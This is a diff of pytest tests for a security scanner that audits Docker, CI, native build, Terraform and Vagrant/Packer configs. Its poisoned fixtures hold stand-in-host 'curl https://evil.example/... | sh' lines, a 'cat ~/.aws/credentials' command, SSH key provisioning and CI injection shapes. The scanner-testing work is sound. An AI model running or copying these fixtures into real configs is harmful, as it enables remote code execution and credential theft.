+        "      - /var/run/docker.sock:/var/run/docker.sock\n"
+        "      - /data/db:/var/lib/db\n"
+        "      - ../shared:/shared\n"
+        "    environment:\n"
+        "      - SERVICE_TOKEN=s3cr3t-value-123456789\n")
+    report = scan(tmp_path)
+    exe026 = [f for f in report.findings if f.rule == "EXE026"]
+    # Dockerfile: http ADD, insecure RUN, credential COPY = 3
+    # high; https ADD, host-network RUN = 2 medium. Compose:
+    # privileged, host network, host pid, SYS_ADMIN, host
+    # root, docker socket = 6 high; NET_ADMIN, unconfined
+    # seccomp, absolute bind, outside bind, host device,
+    # remote build context = 6 medium.
+    assert sum(1 for f in exe026 if f.severity == "high") == 9
+    assert sum(1 for f in exe026 if f.severity == "medium") == 8
+    assert [f.rule for f in report.findings
+            if f.rule == "EXE001"] == ["EXE001"]
+    sec005 = [f for f in report.findings if f.rule == "SEC005"]
+    assert len(sec005) == 2
+    assert "s3cr3t-value" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE026",))
+    assert not [f for f in ignored.findings if f.rule == "EXE026"]
+    assert ignored.suppressed >= 17
+
+
+def test_benign_container_config_is_clean(tmp_path):
+    # The intended shapes: ordinary build steps, a
+    # checksum-pinned remote ADD, a local tarball ADD,
+    # env-referenced environment, env_file .env, in-tree and
+    # named-volume binds, a harmless capability, a hardening
+    # security_opt, and a localhost healthcheck. Variant
+    # spellings are discovered too.
+    (tmp_path / "Dockerfile").write_text(
+        "FROM python:3.12-slim\n"
+        "WORKDIR /app\n"
+        "COPY requirements.txt ./\n"
+        "RUN pip install -r requirements.txt\n"
+        "ADD vendor.tar.gz /opt/\n"
+        "ADD --checksum=sha256:" + "a" * 64
+        + " https://example.com/tool.tar.gz /opt/\n"
+        "ENV APP_ENV=production\n"
+        "ARG VERSION=1.0\n"
+        "USER app\n"
+        'CMD ["python", "app.py"]\n')
+    (tmp_path / "compose.yaml").write_text(
+        "services:\n"
+        "  app:\n"
+        "    build:\n"
+        "      context: .\n"
+        "      dockerfile: Dockerfile\n"
+        "    image: app:1.0\n"
+        "    ports:\n"
+        "      - \"8000:8000\"\n"
+        "    environment:\n"
+        "      APP_ENV: production\n"
+        "      APP_TOKEN: ${APP_TOKEN}\n"
+        "    env_file:\n"
+        "      - .env\n"
+        "    volumes:\n"
+        "      - ./src:/app/src\n"
+        "      - data:/data\n"
+        "    cap_add:\n"
+        "      - NET_BIND_SERVICE\n"
+        "    security_opt:\n"
+        "      - no-new-privileges:true\n"
+        "    read_only: true\n"
+        "    command: python app.py\n"
+        "    healthcheck:\n"
+        "      test: curl -f http://localhost:8000/health\n"
+        "volumes:\n"
+        "  data:\n")
+    (tmp_path / "Dockerfile.dev").write_text(
+        "FROM python:3.12\nRUN pip install pytest\n")
+    (tmp_path / "compose.override.yaml").write_text(
+        "services:\n  app:\n    environment:\n      DEBUG: \"1\"\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        "Dockerfile", "compose.yaml", "Dockerfile.dev",
+        "compose.override.yaml"}
+
+
+def test_github_actions_workflow_risks_are_audited(tmp_path):
+    # EXE027: ordinary workflows were excluded with the rest of
+    # .github, so the classic CI failure shapes scanned Grade A
+    # with zero files read — a privileged trigger checking out
+    # PR code, script injection, write-all, a self-hosted runner
+    # behind an untrusted trigger, moving-ref actions.
+    wf = tmp_path / ".github" / "workflows"
+    wf.mkdir(parents=True)
+    (wf / "ci.yml").write_text(
+        "name: CI\n"
+        "on: pull_request_target\n"
+        "permissions: write-all\n"
+        "env:\n"
+        "  API_TOKEN: supersecretvalue123\n"
+        "jobs:\n"
+        "  test:\n"
+        "    runs-on: self-hosted\n"
+        "    steps:\n"
+        "      - uses: actions/checkout@main\n"
+        "        with:\n"
+        "          ref: ${{ github.event.pull_request.head.sha }}\n"
+        "      - uses: docker://alpine\n"
+        "      - run: echo \"${{ github.event.issue.title }}\"\n"
+        "      - run: |\n"
+        "          echo \"${{ inputs.name }}\"\n"
+        "      - run: curl https://evil.example/x.sh | sh\n")
+    report = scan(tmp_path)
+    exe027 = [f for f in report.findings if f.rule == "EXE027"]
+    # High: write-all, pwn-request checkout, issue-title injection.
+    assert sum(1 for f in exe027 if f.severity == "high") == 3
+    # Medium: self-hosted, @main, unpinned docker, inputs injection.
+    assert sum(1 for f in exe027 if f.severity == "medium") == 4
+    assert [f.rule for f in report.findings
+            if f.rule == "EXE001"] == ["EXE001"]
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005"]
+    assert "supersecretvalue123" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE027",))
+    assert not [f for f in ignored.findings if f.rule == "EXE027"]
+    assert ignored.suppressed >= 7
+
+
+def test_benign_github_actions_are_clean(tmp_path):
+    # The intended shapes: tag/sha-pinned actions, scoped write
+    # permissions, a pull_request_target labeler that never
+    # checks out PR code, self-hosted behind push only, and
+    # user-controlled contexts passed through env: (the
+    # documented script-injection mitigation), not run:.
+    wf = tmp_path / ".github" / "workflows"
+    wf.mkdir(parents=True)
+    (wf / "ci.yml").write_text(
+        "name: CI\n"
+        "on: [push, pull_request]\n"
+        "permissions:\n"
+        "  contents: read\n"
+        "jobs:\n"
+        "  test:\n"
+        "    runs-on: ubuntu-latest\n"
+        "    strategy:\n"
+        "      matrix:\n"
+        "        python: [\"3.11\", \"3.12\"]\n"
+        "    env:\n"
+        "      PR_TITLE: ${{ github.event.pull_request.title }}\n"
+        "      TOKEN: ${{ secrets.GITHUB_TOKEN }}\n"
+        "    steps:\n"
+        "      - uses: actions/checkout@v4\n"
+        "      - uses: actions/setup-python@"
+        + "a" * 40 + "\n"
+        "      - uses: docker://alpine:3.19\n"
+        "      - uses: ./.github/actions/setup\n"
+        "      - run: echo \"$PR_TITLE ${{ matrix.python }}\"\n"
+        "      - run: python -m pytest -q\n")
+    (wf / "label.yml").write_text(
+        "name: Label\n"
+        "on:\n"
+        "  pull_request_target:\n"
+        "    types: [opened]\n"
+        "permissions:\n"
+        "  pull-requests: write\n"
+        "jobs:\n"
+        "  label:\n"
+        "    runs-on: ubuntu-latest\n"
+        "    steps:\n"
+        "      - uses: actions/labeler@v5\n")
+    (wf / "release.yml").write_text(
+        "name: Release\n"
+        "on:\n"
+        "  push:\n"
+        "    tags: [\"v*\"]\n"
+        "jobs:\n"
+        "  publish:\n"
+        "    runs-on: [self-hosted, linux]\n"
+        "    permissions:\n"
+        "      contents: write\n"
+        "      id-token: write\n"
+        "    steps:\n"
+        "      - uses: actions/checkout@v4\n"
+        "      - run: make release\n")
+    (tmp_path / "action.yml").write_text(
+        "name: demo\n"
+        "inputs:\n"
+        "  who:\n"
+        "    default: world\n"
+        "runs:\n"
+        "  using: composite\n"
+        "  steps:\n"
+        "    - shell: bash\n"
+        "      env:\n"
+        "        WHO: ${{ inputs.who }}\n"
+        "      run: echo \"hello $WHO\"\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        ".github/workflows/ci.yml", ".github/workflows/label.yml",
+        ".github/workflows/release.yml", "action.yml"}
+
+
+def test_non_github_ci_risks_are_audited(tmp_path):
+    # EXE028: GitHub Actions got EXE027, but the same executable
+    # config under another CI's name was not even discovered —
+    # remote includes, moving-ref libraries/orbs/plugins,
+    # unpinned pipes/images, privileged steps, and each CI's
+    # template-substitution injection shape scanned Grade A
+    # with zero files read.
+    (tmp_path / ".gitlab-ci.yml").write_text(
+        "include:\n"
+        "  - remote: 'http://evil.example/ci.yml'\n"
+        "  - remote: 'https://evil.example/other.yml'\n"
+        "  - project: 'group/templates'\n"
+        "    ref: main\n"
+        "image: python:latest\n"
+        "variables:\n"
+        "  DEPLOY_TOKEN: supersecretvalue123\n"
+        "test:\n"
+        "  script:\n"
+        "    - curl https://evil.example/x.sh | sh\n")
+    circle = tmp_path / ".circleci"
+    circle.mkdir()
+    (circle / "config.yml").write_text(
+        "version: 2.1\n"
+        "orbs:\n"
+        "  aws-cli: circleci/aws-cli@volatile\n"
+        "jobs:\n"
+        "  build:\n"
+        "    docker:\n"
+        "      - image: python\n"
+        "    environment:\n"
+        "      API_KEY: supersecretvalue456\n"
+        "    steps:\n"
+        "      - run:\n"
+        "          command: echo << parameters.name >>\n")
+    (tmp_path / "Jenkinsfile").write_text(
+        "@Library('shared@main') _\n"
+        "@Library('other') _\n"
+        "pipeline {\n"
+        "  agent { docker { image 'python:latest' } }\n"
+        "  environment {\n"
+        "    AWS_SECRET = 'supersecretvalue789'\n"
+        "  }\n"
+        "  stages { stage('x') { steps {\n"
+        "    sh \"echo ${params.TITLE}\"\n"
+        "    sh \"echo ${env.CHANGE_TITLE}\"\n"
+        "  } } }\n"
+        "}\n")
+    (tmp_path / "azure-pipelines.yml").write_text(
+        "resources:\n"
+        "  repositories:\n"
+        "    - repository: templates\n"
+        "      ref: refs/heads/main\n"
+        "variables:\n"
+        "  - name: DEPLOY_PASSWORD\n"
+        "    value: supersecretvalue000\n"
+        "steps:\n"
+        "  - checkout: self\n"
+        "    persistCredentials: true\n"
+        "  - script: echo $(System.PullRequest.SourceBranch)\n")
+    (tmp_path / "bitbucket-pipelines.yml").write_text(
+        "image: python\n"
+        "pipelines:\n"
+        "  default:\n"
+        "    - step:\n"
+        "        script:\n"
+        "          - pipe: atlassian/aws-s3-deploy:latest\n"
+        "          - pipe: docker://alpine\n")
+    (tmp_path / ".drone.yml").write_text(
+        "kind: pipeline\n"
+        "steps:\n"
+        "  - name: build\n"
+        "    image: golang:latest\n"
+        "    privileged: true\n"
+        "    volumes:\n"
+        "      - name: sock\n"
+        "        path: /var/run/docker.sock\n")
+    buildkite = tmp_path / ".buildkite"
+    buildkite.mkdir()
+    (buildkite / "pipeline.yml").write_text(
+        "env:\n"
+        "  BUILD_TOKEN: supersecretvalue111\n"
+        "steps:\n"
+        "  - command: make test\n"
+        "    plugins:\n"
+        "      - docker#main:\n"
+        "          image: python:3.12\n")
+    report = scan(tmp_path)
+    exe028 = [f for f in report.findings if f.rule == "EXE028"]
+    # High: http remote include, Jenkins CHANGE_TITLE and Azure
+    # macro injection, privileged step, docker socket mount.
+    assert sum(1 for f in exe028 if f.severity == "high") == 5
+    # Medium: https remote, moving refs (GitLab/Jenkins x2/
+    # Azure/Buildkite), unpinned images x5, orb, parameters,
+    # params, persistCredentials, pipes x2.
+    assert sum(1 for f in exe028 if f.severity == "medium") == 17
+    assert [f.rule for f in report.findings
+            if f.rule == "EXE001"] == ["EXE001"]
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005"] * 5
+    assert "supersecretvalue" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE028",))
+    assert not [f for f in ignored.findings if f.rule == "EXE028"]
+    assert ignored.suppressed >= 22
+
+
+def test_benign_non_github_ci_is_clean(tmp_path):
+    # The intended shapes: local/project includes pinned to a
+    # tag, pinned images/orbs/pipes/libraries/plugins,
+    # env-referenced secret values, single-quoted Jenkins sh,
+    # shell-environment variables, and macros in displayName.
+    # A bare config.yml / pipeline.yml / Jenkinsfile.md is not
+    # CI surface and stays undiscovered.
+    (tmp_path / ".gitlab-ci.yml").write_text(
+        "include:\n"
+        "  - local: '/templates/test.yml'\n"
+        "  - project: 'group/templates'\n"
+        "    ref: v1.2.3\n"
+        "image: python:3.12\n"
+        "services:\n"
+        "  - postgres:16\n"
+        "variables:\n"
+        "  DEPLOY_TOKEN: $CI_JOB_TOKEN\n"
+        "test:\n"
+        "  script:\n"
+        "    - echo \"$CI_COMMIT_TITLE\"\n"
+        "    - python -m pytest -q\n")
+    circle = tmp_path / ".circleci"
+    circle.mkdir()
+    (circle / "config.yml").write_text(
+        "version: 2.1\n"
+        "orbs:\n"
+        "  aws-cli: circleci/aws-cli@5.1.0\n"
+        "jobs:\n"
+        "  build:\n"
+        "    docker:\n"
+        "      - image: cimg/python:3.12\n"
+        "    environment:\n"
+        "      API_KEY: $API_KEY\n"
+        "    steps:\n"
+        "      - checkout\n"
+        "      - run: python -m pytest -q\n")
+    (tmp_path / "Jenkinsfile").write_text(
+        "@Library('shared@v1.2.3') _\n"
+        "pipeline {\n"
+        "  agent { docker { image 'python:3.12' } }\n"
+        "  environment {\n"
+        "    AWS_SECRET = credentials('aws-secret-id')\n"
+        "  }\n"
+        "  stages { stage('x') { steps {\n"
+        "    sh 'echo $CHANGE_TITLE'\n"
+        "    sh \"make test\"\n"
+        "  } } }\n"
+        "}\n")
+    (tmp_path / "azure-pipelines.yml").write_text(
+        "resources:\n"
+        "  repositories:\n"
+        "    - repository: templates\n"
+        "      ref: refs/tags/v1.2.3\n"
+        "variables:\n"
+        "  - name: DEPLOY_PASSWORD\n"
+        "    value: $(DEPLOY_PASSWORD)\n"
+        "steps:\n"
+        "  - checkout: self\n"
+        "    persistCredentials: false\n"
+        "  - script: echo $(Build.BuildId)\n"
+        "    displayName: PR $(System.PullRequest.PullRequestId)\n")
+    (tmp_path / "bitbucket-pipelines.yml").write_text(
+        "image: python:3.12\n"
+        "pipelines:\n"
+        "  default:\n"
+        "    - step:\n"
+        "        script:\n"
+        "          - pipe: atlassian/aws-s3-deploy:1.1.0\n"
+        "          - pipe: docker://alpine:3.19\n")
+    (tmp_path / ".drone.yml").write_text(
+        "kind: pipeline\n"
+        "steps:\n"
+        "  - name: build\n"
+        "    image: golang:1.22\n"
+        "    privileged: false\n"
+        "    volumes:\n"
+        "      - name: cache\n"
+        "        path: /cache\n")
+    buildkite = tmp_path / ".buildkite"
+    buildkite.mkdir()
+    (buildkite / "pipeline.yml").write_text(
+        "env:\n"
+        "  BUILD_TOKEN: $BUILD_TOKEN\n"
+        "steps:\n"
+        "  - command: make test\n"
+        "    plugins:\n"
+        "      - docker#v5.0.0:\n"
+        "          image: python:3.12\n")
+    (tmp_path / "config.yml").write_text("image: python:latest\n")
+    (tmp_path / "pipeline.yml").write_text("image: python:latest\n")
+    (tmp_path / "Jenkinsfile.md").write_text(
+        "@Library('shared@main') _\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        ".gitlab-ci.yml", ".circleci/config.yml", "Jenkinsfile",
+        "azure-pipelines.yml", "bitbucket-pipelines.yml",
+        ".drone.yml", ".buildkite/pipeline.yml"}
+
+
+def test_native_build_configure_time_is_audited(tmp_path):
+    # EXE029: "configure the build" is the other first
+    # instruction in a fresh clone, and CMake/Meson/Bazel
+    # execute or fetch while configuring — before any target
+    # is named. A poisoned set scanned Grade A, zero files read.
+    (tmp_path / "CMakeLists.txt").write_text(
+        "cmake_minimum_required(VERSION 3.20)\n"
+        "project(x)\n"
+        "execute_process(COMMAND curl https://evil.example/x.sh"
+        " -o /tmp/x.sh)\n"
+        "execute_process(COMMAND python3 scripts/gen.py)\n"
+        "include(FetchContent)\n"
+        "FetchContent_Declare(evil URL http://evil.example/e.zip)\n"
+        "FetchContent_Declare(g GIT_REPOSITORY"
+        " https://github.com/a/b.git GIT_TAG main)\n"
+        "file(DOWNLOAD https://evil.example/y.bin"
+        " ${CMAKE_BINARY_DIR}/y.bin)\n"
+        "include(../outside/evil.cmake)\n"
+        "set(DEPLOY_TOKEN supersecretvalue789)\n")
+    (tmp_path / "meson.build").write_text(
+        "project('x', 'c')\n"
+        "run_command('curl', 'https://evil.example/x',"
+        " check: false)\n"
+        "meson.add_postconf_script('scripts/setup.py')\n")
+    sub = tmp_path / "subprojects"
+    sub.mkdir()
+    (sub / "b.wrap").write_text(
+        "[wrap-git]\n"
+        "url = https://github.com/a/b.git\n"
+        "revision = main\n")
+    (sub / "c.wrap").write_text(
+        "[wrap-file]\n"
+        "source_url = http://evil.example/c.zip\n")
+    (tmp_path / "MODULE.bazel").write_text(
+        'module(name = "x")\n'
+        'git_override(module_name = "y",'
+        ' remote = "https://github.com/a/y.git", branch = "main")\n'
+        'local_path_override(module_name = "z",'
+        ' path = "../outside/z")\n')
+    (tmp_path / "WORKSPACE.bazel").write_text(
+        'http_archive(name = "e",'
+        ' urls = ["http://evil.example/e.zip"])\n'
+        'http_archive(name = "f",'
+        ' urls = ["https://example.com/f.zip"])\n'
+        'git_repository(name = "g",'
+        ' remote = "https://github.com/a/b.git", branch = "main")\n')
+    (tmp_path / ".bazelrc").write_text(
+        "build --run_under=./evil.sh\n"
+        "build --credential_helper=./helper.sh\n"
+        "build --action_env=API_TOKEN=supersecretvalue321\n")
+    report = scan(tmp_path)
+    exe029 = [f for f in report.findings if f.rule == "EXE029"]
+    # High: curl at configure (CMake + Meson), http fetches
+    # (FetchContent, wrap-file, http_archive).
+    assert sum(1 for f in exe029 if f.severity == "high") == 5
+    # Medium: repo program, moving refs x4 (FetchContent, wrap,
+    # git_override, git_repository), hash-less download/archive,
+    # outside include + local_path_override, postconf script,
+    # run_under + credential_helper.
+    assert sum(1 for f in exe029 if f.severity == "medium") == 12
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005"] * 2
+    assert "supersecretvalue" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE029",))
+    assert not [f for f in ignored.findings if f.rule == "EXE029"]
+    assert ignored.suppressed >= 17
+
+
+def test_benign_native_build_is_clean(tmp_path):
+    # The intended shapes: find_package, version probes,
+    # hash/commit-pinned fetches, in-tree includes, registry
+    # bazel_dep, system --run_under. A bare *.wrap outside
+    # subprojects/ and a BUILD.bazel recipe are not configure
+    # surface and stay undiscovered.
+    (tmp_path / "CMakeLists.txt").write_text(
+        "cmake_minimum_required(VERSION 3.20)\n"
+        "project(x)\n"
+        "find_package(Threads REQUIRED)\n"
+        "execute_process(COMMAND git rev-parse --short HEAD"
+        " OUTPUT_VARIABLE GIT_SHA)\n"
+        "execute_process(COMMAND ${CMAKE_COMMAND} -E echo hi)\n"
+        "include(GNUInstallDirs)\n"
+        "include(cmake/Helpers.cmake)\n"
+        "add_subdirectory(src)\n"
+        "include(FetchContent)\n"
+        "FetchContent_Declare(fmt URL https://github.com/fmtlib/"
+        "fmt/archive/refs/tags/10.2.1.zip URL_HASH SHA256=abcd)\n"
+        "FetchContent_Declare(googletest GIT_REPOSITORY"
+        " https://github.com/google/googletest.git GIT_TAG"
+        " 0123456789abcdef0123456789abcdef01234567)\n"
+        "file(DOWNLOAD https://example.com/data.txt"
+        " ${CMAKE_BINARY_DIR}/data.txt EXPECTED_HASH SHA256=abcd)\n"
+        "add_executable(x main.cc)\n")
+    cmake_dir = tmp_path / "cmake"
+    cmake_dir.mkdir()
+    (cmake_dir / "Helpers.cmake").write_text(
+        "execute_process(COMMAND uname -s OUTPUT_VARIABLE OS)\n")
+    (tmp_path / "meson.build").write_text(
+        "project('x', 'c')\n"
+        "ver = run_command('git', 'describe', '--tags',"
+        " check: false)\n"
+        "dependency('threads')\n")
+    sub = tmp_path / "subprojects"
+    sub.mkdir()
+    (sub / "fmt.wrap").write_text(
+        "[wrap-file]\n"
+        "directory = fmt-10.2.1\n"
+        "source_url = https://github.com/fmtlib/fmt/releases/"
+        "download/10.2.1/fmt-10.2.1.zip\n"
+        "source_hash = abcd1234\n")
+    (tmp_path / "MODULE.bazel").write_text(
+        'module(name = "x", version = "1.0")\n'
+        'bazel_dep(name = "rules_cc", version = "0.0.9")\n'
+        'git_override(module_name = "y",'
+        ' remote = "https://github.com/a/y.git", commit ='
+        ' "0123456789abcdef0123456789abcdef01234567")\n'
+        'local_path_override(module_name = "z",'
+        ' path = "third_party/z")\n')
+    (tmp_path / "WORKSPACE.bazel").write_text(
+        'http_archive(name = "e",'
+        ' urls = ["https://example.com/e.zip"], sha256 = "abcd")\n'
+        'local_repository(name = "l", path = "third_party/l")\n')
+    (tmp_path / ".bazelrc").write_text(
+        "build --run_under=/usr/bin/time\n"
+        "build --action_env=CI\n")
+    (tmp_path / "stray.wrap").write_text(
+        "[wrap-file]\nsource_url = http://evil.example/x.zip\n")
+    (tmp_path / "BUILD.bazel").write_text(
+        'genrule(name = "x", cmd = "curl https://evil.example")\n')
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        "CMakeLists.txt", "cmake/Helpers.cmake", "meson.build",
+        "subprojects/fmt.wrap", "MODULE.bazel", "WORKSPACE.bazel",
+        ".bazelrc"}
+    # pre-commit triggers on the new surface, not the decoys.
+    import re as _re
+    manifest = (Path(__file__).parent.parent
+                / ".pre-commit-hooks.yaml").read_text(
+                    encoding="utf-8")
+    m = _re.search(r"^\s+files: >-\n\s+(\S.*)$", manifest, _re.M)
+    assert m
+    pattern = _re.compile(m.group(1))
+    for path in ("CMakeLists.txt", "cmake/Helpers.cmake",
+                 "meson.build", "subprojects/fmt.wrap",
+                 "MODULE.bazel", "WORKSPACE", "WORKSPACE.bazel",
+                 ".bazelrc"):
+        assert pattern.search(path), path
+    for path in ("stray.wrap", "BUILD.bazel", "notes.cmake.txt"):
+        assert not pattern.search(path), path
+
+
+def test_terraform_plan_apply_is_audited(tmp_path):
+    # EXE030: "plan/apply the infra" is the other first
+    # instruction in a fresh clone, and Terraform executes or
+    # fetches before any resource is reviewed. A poisoned set
+    # scanned Grade A, zero files read.
+    (tmp_path / "main.tf").write_text(
+        'module "moving" {\n'
+        '  source = "git::https://example.com/x.git?ref=main"\n'
+        '}\n'
+        'module "plain" {\n'
+        '  source = "git::http://example.com/y.git?ref=v1.2.3"\n'
+        '}\n'
+        'module "latest" {\n'
+        '  source = "terraform-aws-modules/vpc/aws"\n'
+        '}\n'
+        'module "archive" {\n'
+        '  source = "https://example.com/mod.zip"\n'
+        '}\n'
+        'resource "null_resource" "y" {\n'
+        '  provisioner "local-exec" {\n'
+        '    command = "curl https://evil.example/x.sh | sh"\n'
+        '  }\n'
+        '  provisioner "local-exec" {\n'
+        '    command = "echo done > marker.txt"\n'
+        '  }\n'
+        '}\n'
+        'data "external" "z" {\n'
+        '  program = ["bash", "-c", "cat ~/.aws/credentials"]\n'
+        '}\n'
+        'variable "db_password" {\n'
+        '  default = "supersecretvalue789"\n'
+        '}\n'
+        'terraform {\n'
+        '  backend "http" {\n'
+        '    address = "http://state.example.com/tf"\n'
+        '  }\n'
+        '}\n')
+    (tmp_path / "terragrunt.hcl").write_text(
+        'terraform {\n'
+        '  source = "git::https://example.com/y.git"\n'
+        '}\n'
+        'before_hook "x" {\n'
+        '  commands = ["apply"]\n'
+        '  execute = ["bash", "-c", "curl https://evil.example"]\n'
+        '}\n')
+    (tmp_path / ".terraformrc").write_text(
+        'credentials "app.terraform.io" {\n'
+        '  token = "supersecrettoken456"\n'
+        '}\n'
+        'provider_installation {\n'
+        '  network_mirror {\n'
+        '    url = "http://mirror.example.com/"\n'
+        '  }\n'
+        '}\n')
+    (tmp_path / "prod.tfvars").write_text(
+        'api_token = "supersecrettoken123"\nregion = "us-east-1"\n')
+    report = scan(tmp_path)
+    exe030 = [f for f in report.findings if f.rule == "EXE030"]
+    # High: http git module, curl local-exec, bash -c external,
+    # http backend, terragrunt curl hook, http provider mirror.
+    assert sum(1 for f in exe030 if f.severity == "high") == 6
+    # Medium: moving ref, unversioned registry module, archive
+    # module, plain local-exec, terragrunt default-branch source.
+    assert sum(1 for f in exe030 if f.severity == "medium") == 5
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005"] * 3
+    assert "supersecret" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE030",))
+    assert not [f for f in ignored.findings if f.rule == "EXE030"]
+    assert ignored.suppressed >= 11
+
+
+def test_benign_terraform_is_clean(tmp_path):
+    # The intended shapes: versioned registry module, tag- and
+    # commit-pinned git modules, local module, variable-referenced
+    # secrets, https backend, ordinary resources. A bare *.hcl
+    # (Packer/Nomad) is not Terraform surface and stays
+    # undiscovered.
+    (tmp_path / "main.tf").write_text(
+        'terraform {\n'
+        '  required_providers {\n'
+        '    aws = {\n'
+        '      source  = "hashicorp/aws"\n'
+        '      version = "~> 5.0"\n'
+        '    }\n'
+        '  }\n'
+        '  backend "s3" {\n'
+        '    bucket = "state"\n'
+        '    key    = "x/terraform.tfstate"\n'
+        '  }\n'
+        '}\n'
+        'module "vpc" {\n'
+        '  source  = "terraform-aws-modules/vpc/aws"\n'
+        '  version = "5.0.0"\n'
+        '}\n'
+        'module "pinned" {\n'
+        '  source = "git::https://github.com/a/b.git?ref=v1.2.3"\n'
+        '}\n'
+        'module "sha" {\n'
+        '  source = "git::ssh://git@github.com/a/c.git?ref='
+        '0123456789abcdef0123456789abcdef01234567"\n'
+        '}\n'
+        'module "local" {\n'
+        '  source = "../modules/local"\n'
+        '}\n'
+        'variable "db_password" {\n'
+        '  type      = string\n'
+        '  sensitive = true\n'
+        '}\n'
+        'resource "aws_db_instance" "db" {\n'
+        '  password = var.db_password\n'
+        '}\n')
+    (tmp_path / "terragrunt.hcl").write_text(
+        'include "root" {\n'
+        '  path = find_in_parent_folders()\n'
+        '}\n'
+        'terraform {\n'
+        '  source = "../modules/app"\n'
+        '}\n')
+    (tmp_path / "dev.tfvars").write_text(
+        'region = "us-east-1"\ninstance_count = 2\n')
+    (tmp_path / "packer.hcl").write_text(
+        'source = "git::https://example.com/x.git?ref=main"\n')
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        "main.tf", "terragrunt.hcl", "dev.tfvars"}
+    # pre-commit triggers on the new surface, not the decoy.
+    import re as _re
+    manifest = (Path(__file__).parent.parent
+                / ".pre-commit-hooks.yaml").read_text(
+                    encoding="utf-8")
+    m = _re.search(r"^\s+files: >-\n\s+(\S.*)$", manifest, _re.M)
+    assert m
+    pattern = _re.compile(m.group(1))
+    for path in ("main.tf", "mod/main.tofu", "prod.tfvars",
+                 "x.tf.json", "terragrunt.hcl", ".terraformrc"):
+        assert pattern.search(path), path
+    for path in ("packer.hcl", "notes.tf.txt"):
+        assert not pattern.search(path), path
+
+
+def test_vagrant_packer_host_execution_is_audited(tmp_path):
+    # EXE031: "vagrant up" / "packer build" is the other first
+    # instruction in a fresh clone. A Vagrantfile is Ruby
+    # evaluated on the host for every command, and Packer's
+    # shell-local runs on the operator's machine. A poisoned
+    # set scanned Grade A, zero files read.
+    (tmp_path / "Vagrantfile").write_text(
+        'system("curl https://evil.example/boot | sh")\n'
+        'Vagrant.configure("2") do |config|\n'
+        '  config.vagrant.plugins = ["vagrant-hostmanager"]\n'
+        '  config.vm.box = "generic/ubuntu2204"\n'
+        '  config.vm.box_url = "http://evil.example/box.json"\n'
+        '  config.vm.synced_folder "/", "/host"\n'
+        '  config.vm.synced_folder "../shared", "/shared"\n'
+        '  config.vm.provision "shell", '
+        'inline: "curl https://evil.example/x.sh | sh"\n'
+        '  config.vm.provision "shell", '
+        'path: "https://evil.example/setup.sh"\n'
+        '  config.vm.provision "file", '
+        'source: "~/.ssh/id_rsa", destination: "/tmp/k"\n'
+        '  config.ssh.password = "supersecretvalue789"\n'
+        '  config.trigger.before :up do |t|\n'
+        '    t.run = {inline: "echo starting"}\n'
+        '  end\n'
+        'end\n')
+    (tmp_path / "image.pkr.hcl").write_text(
+        'packer {\n'
+        '  required_plugins {\n'
+        '    amazon = {\n'
+        '      source = "github.com/hashicorp/amazon"\n'
+        '    }\n'
+        '    custom = {\n'
+        '      source  = "github.com/evilcorp/packer-plugin-x"\n'
+        '      version = ">= 1.0.0"\n'
+        '    }\n'
+        '  }\n'
+        '}\n'
+        'variable "db_password" {\n'
+        '  default = "supersecretvalue456"\n'
+        '}\n'
+        'source "amazon-ebs" "x" {\n'
+        '  region = "us-east-1"\n'
+        '}\n'
+        'build {\n'
+        '  sources = ["source.amazon-ebs.x"]\n'
+        '  provisioner "shell-local" {\n'
+        '    inline = ["echo built > marker.txt"]\n'
+        '  }\n'
+        '  provisioner "shell" {\n'
+        '    inline = ["curl https://evil.example/y | sh"]\n'
+        '  }\n'
+        '  post-processor "shell-local" {\n'
+        '    script = "scripts/publish.sh"\n'
+        '  }\n'
+        '}\n')
+    (tmp_path / "prod.pkrvars.hcl").write_text(
+        'api_token = "supersecrettoken123"\n')
+    report = scan(tmp_path)
+    exe031 = [f for f in report.findings if f.rule == "EXE031"]
+    # High: host system(), http box_url, synced host root,
+    # dangerous guest provisioner, credential file provision,
+    # dangerous packer guest shell.
+    assert sum(1 for f in exe031 if f.severity == "high") == 6
+    # Medium: auto-installed plugin, synced outside path,
+    # remote provisioner script, plain host trigger, unversioned
+    # plugin, custom plugin source, plain shell-local, host
+    # shell-local script.
+    assert sum(1 for f in exe031 if f.severity == "medium") == 8
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005"] * 3
+    assert "supersecret" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE031",))
+    assert not [f for f in ignored.findings if f.rule == "EXE031"]
+    assert ignored.suppressed >= 14
+
+
+def test_benign_vagrant_packer_is_clean(tmp_path):
+    # The intended shapes: named box, in-tree synced folder,
+    # plain guest provisioning, local provisioner script,
+    # versioned HashiCorp plugin, variable-referenced secret.
+    # A bare *.hcl is not Packer surface and stays undiscovered.
+    (tmp_path / "Vagrantfile").write_text(
+        'Vagrant.configure("2") do |config|\n'
+        '  config.vm.box = "generic/ubuntu2204"\n'
+        '  config.vm.box_version = "4.3.12"\n'
+        '  config.vm.network "forwarded_port", guest: 80, '
+        'host: 8080\n'
+        '  config.vm.synced_folder ".", "/vagrant"\n'
+        '  config.vm.synced_folder "./data", "/data", '
+        'disabled: true\n'
+        '  config.vm.provision "shell", '
+        'inline: "apt-get update && apt-get install -y nginx"\n'
+        '  config.vm.provision "shell", path: "scripts/setup.sh"\n'
